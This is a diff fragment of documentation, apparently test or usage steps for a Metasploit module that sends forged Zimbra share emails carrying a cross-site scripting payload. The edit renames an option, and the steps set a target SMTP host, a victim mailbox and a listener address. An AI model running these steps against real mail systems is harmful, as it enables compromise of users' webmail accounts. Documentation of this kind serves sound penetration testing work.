@@ -75,7 +75,7 @@ its credentials for the independent access and cleanup checks.
 
 1. Start Metasploit Framework from the source checkout.
 2. Run: `use auxiliary/admin/smtp/zimbra_forged_share_xss`
-3. Run: `set RHOST <zimbra-smtp-host>`
+3. Run: `set RHOSTS <zimbra-smtp-host>` (one SMTP relay; `RHOST` is an alias).
 4. Run: `set MAILTO <victim-mailbox>`
 5. Run `set CLIENT CLASSIC` or `set CLIENT MODERN`, and set `MAILFROM` to an address the SMTP server accepts.
 6. Set `SRVHOST` to the listener address. Set `URIHOST` as well when the
